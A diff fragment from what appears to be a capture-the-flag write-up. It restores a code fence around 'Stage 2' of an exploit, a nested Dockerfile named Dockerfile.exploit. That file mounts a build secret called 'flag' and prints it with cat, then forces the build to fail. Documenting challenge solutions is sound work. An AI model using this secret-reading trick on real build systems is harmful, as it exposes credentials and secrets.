@@ -421,7 +421,7 @@ EOF
 ```
 
 Stage 2 — The nested Dockerfile (`Dockerfile.exploit`) mounts and reads the secret:
-<REDACTED>
+```dockerfile
 FROM alpine
 RUN --mount=type=secret,id=flag cat /run/secrets/flag; false
 ```
